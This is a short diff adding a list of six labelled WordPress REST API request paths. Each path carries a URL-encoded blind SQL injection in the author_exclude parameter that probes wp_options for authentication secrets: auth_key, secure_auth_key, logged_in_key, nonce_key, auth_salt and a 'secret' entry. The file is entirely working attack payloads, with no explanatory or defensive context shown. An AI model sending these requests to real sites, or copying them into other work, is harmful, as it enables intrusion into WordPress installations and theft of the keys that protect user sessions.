@@ -1,0 +1,6 @@
+ak	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%3D'auth_key'))%3E0--%20-
+sk	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%3D'secure_auth_key'))%3E0--%20-
+lk	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%3D'logged_in_key'))%3E0--%20-
+nk	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%3D'nonce_key'))%3E0--%20-
+as	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%3D'auth_salt'))%3E0--%20-
+skey	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20option_value%20FROM%20wp_options%20WHERE%20option_name%3D'secret'))%3E0--%20-
